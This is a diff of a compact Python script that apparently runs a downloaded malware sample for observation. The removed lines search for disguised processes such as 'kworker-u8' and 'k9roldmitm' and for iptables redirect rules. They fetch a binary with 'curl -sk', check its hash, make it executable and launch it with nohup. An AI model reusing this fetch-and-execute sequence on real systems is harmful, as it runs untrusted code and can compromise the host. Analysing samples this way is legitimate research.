@@ -1,41 +1,6 @@
-def ps():
- return sh("ps -eo pid,ppid,comm,args|grep -iE 'udev-eventd|kworker-u8|ac0e|fwd\\.py|k9roldmitm'|grep -v grep").strip()
-def ipt():
- return sh("iptables -t nat -S OUTPUT 2>/dev/null|grep -E 'REDIRECT|9443'").strip()
-def lks():
- return [f for f in glob.glob('/tmp/.k9r*lock') if f!=LK]
-L('PRE',ps().replace(chr(10),' | ')[:400])
-L('PREIPT',ipt().replace(chr(10),' | ')[:400])
-L('PRELK',' '.join(lks())[:200])
-time.sleep(20)
-ok=0
-for i in range(8):
- b=ps();p=ipt();k=lks()
- if not b and not p and not k:
-  ok=1;break
- L('WAIT',i,T(),'PS',b.replace(chr(10),' | ')[:200],'IPT',p.replace(chr(10),' | ')[:200],'LK',' '.join(k)[:100])
- time.sleep(60)
-if not ok:
- L('BUSY',T());L('===END===');sh('rm -f '+LK);sys.exit(0)
-L('FREE',T())
-b=ps()
-if b:
- L('RACE',b.replace(chr(10),' | ')[:200]);L('===END===');sh('rm -f '+LK);sys.exit(0)
-sz=0
-try: sz=os.path.getsize(S)
-except: sz=0
-h=sh('sha256sum '+S+' 2>/dev/null').split(' ')[0]
-L('DL0',sz,h)
-if sz!=SZ or h!=SHA:
- L('DL',sh('curl -sk -m 180 -o '+S+' -w "DL %{http_code} %{size_download}" '+URL).strip())
- try: sz=os.path.getsize(S)
- except: sz=0
- h=sh('sha256sum '+S+' 2>/dev/null').split(' ')[0]
-L('SZ',sz,'SHA',h)
-if sz!=SZ or h!=SHA:
- L('OLD_SAMPLE_GONE');L('===END===');sh('rm -f '+LK);sys.exit(0)
-sh('chmod +x '+S)
-sh('mkdir -p '+D+' '+FD+'/home')
-L('DF',sh('df -h /tmp|tail -1').strip())
-base=set(p for p in os.listdir('/proc') if p.isdigit())
-L('RUN',sh('cd '+FD+' && HOME='+FD+'/home nohup '+S+' > '+LG+' 2>&1 & echo SPID $!').strip()[:200])
+SHA='3f1819476d0bd64c64ec7c5fc13efafdaeaf3952d385b064d0d757e1e0079eb5';SZ=7804892
+def sh(c):
+ try:
+  o=subprocess.Popen(c,shell=True,stdout=subprocess.PIPE,stderr=subprocess.STDOUT).communicate()[0]
+  return o if isinstance(o,str) else o.decode('latin1')
+ except Exception as e: return repr(e)
